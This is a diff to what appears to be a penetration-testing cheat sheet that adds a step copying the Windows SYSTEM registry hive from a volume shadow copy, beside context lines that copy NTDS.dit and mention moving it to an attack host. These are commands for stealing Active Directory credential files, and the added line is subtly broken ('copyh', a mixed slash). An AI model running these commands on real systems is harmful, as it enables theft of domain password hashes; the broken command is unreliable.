@@ -75,7 +75,10 @@ vssadmin CREATE SHADOW /For=C:
 cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\NTDS.dit <DIRECTORY TO PLACE NTDS.dit>
 ```
 
-
+#### Copying `SYSTEM` from VSS
+```bash
+cmd.exe /c copyh \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows/System32\config\SYSTEM <DIRECTORY TO PLACE SYSTEM FILE>
+```
 
 #### Transferring `NTDS.dit` to attack host
 ```bash
